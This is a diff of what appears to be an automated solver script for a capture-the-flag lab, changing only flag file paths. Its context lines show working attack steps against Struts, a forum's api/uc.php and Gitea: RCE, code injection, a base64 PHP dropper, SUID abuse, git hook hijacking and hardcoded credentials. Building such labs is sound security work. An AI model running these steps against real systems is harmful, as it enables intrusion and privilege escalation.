@@ -149,7 +149,7 @@ print("== hop1: 隐藏反代 → S2-045 RCE（api，root）==", flush=True)
 out = api_exec("id")
 step("S2-045 经反代 RCE", "uid=0" in out, out.strip()[:60])
 
-flag1 = expect_hex64(api_exec("cat /opt/cyberfield/portal-flag"))
+flag1 = expect_hex64(api_exec("cat /opt/sysfield/portal-flag"))
 step("flag1 portal-flag", flag_ok("portal-flag", flag1), flag1)
 
 notes = api_exec("cat /opt/app/notes/wiki-backup-202603.txt")
@@ -221,7 +221,7 @@ curl -s -b cj2 -c cj2 "$B/install/index.php?method=ext_info" > /dev/null
 curl -s -X POST "$B/api/uc.php" --data-urlencode "1=echo \`id\`;" | grep -q "uid=33" && echo "CONFIG_INJECTED" || echo "INJECT_FAIL"
 
 # 5) 后门触发 + SUID php 读 root flag
-RDR=$(printf '<?php readfile("/opt/cyberfield/forum-flag");' | base64 | tr -d "\n")
+RDR=$(printf '<?php readfile("/opt/sysfield/forum-flag");' | base64 | tr -d "\n")
 curl -s -X POST "$B/api/uc.php" --data-urlencode "1=echo \`echo $RDR | base64 -d | tee /tmp/rf.php\`;" > /dev/null
 curl -s -X POST "$B/api/uc.php" --data-urlencode "1=echo \`php /tmp/rf.php\`;" | grep -o "[0-9a-f]\{64\}" | head -1
 '''
@@ -268,7 +268,7 @@ curl -s -b cj3 -o /dev/null -w "%{http_code}" "$B/zhangwei/deploy-scripts/settin
 # 编辑 post-receive 钩子并推送触发
 CSRF3=$(curl -s -b cj3 "$B/zhangwei/deploy-scripts/settings/hooks/git/post-receive" | csrf_of)
 curl -s -b cj3 -X POST "$B/zhangwei/deploy-scripts/settings/hooks/git/post-receive" \
-  --data-urlencode "_csrf=$CSRF3" --data-urlencode "content=cat /opt/cyberfield/gitea-flag" -o /dev/null
+  --data-urlencode "_csrf=$CSRF3" --data-urlencode "content=cat /opt/sysfield/gitea-flag" -o /dev/null
 git clone -q "http://zhangwei:Zw%402024%21HR@__GITEA__:3000/zhangwei/deploy-scripts.git" repo
 cd repo
 git config user.email z@z && git config user.name z && echo x >> README.md
